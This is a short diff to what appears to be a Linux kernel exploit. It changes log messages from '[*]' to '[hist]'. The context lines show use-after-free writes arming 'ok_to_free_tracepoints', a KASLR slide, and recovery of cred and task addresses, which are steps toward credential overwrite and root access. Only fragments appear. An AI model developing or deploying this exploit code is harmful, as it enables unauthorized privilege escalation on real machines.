@@ -188,7 +188,7 @@ static int mode_write(void)
         ring_restore();
         return 1;
     }
-    wlog("[*] write: arming ok_to_free_tracepoints with one UAF write\n");
+    wlog("[hist] write: arming ok_to_free_tracepoints with one UAF write\n");
     rc = hist_arm_oktf(g_slide);
     if (rc == 0) {
         /* H2 is gone after the fire; the synthetic event is no longer used. */
@@ -267,7 +267,7 @@ static int mode_run(void)
         }
     }
 
-    wlog("[*] cred=%#llx task=%#llx; starting UAF writes\n", cred, task);
+    wlog("[hist] cred=%#llx task=%#llx; starting UAF writes\n", cred, task);
     if (hist_arm_oktf(g_slide) != 0) {
         wlog("[!] arm failed; aborting\n");
         goto out;
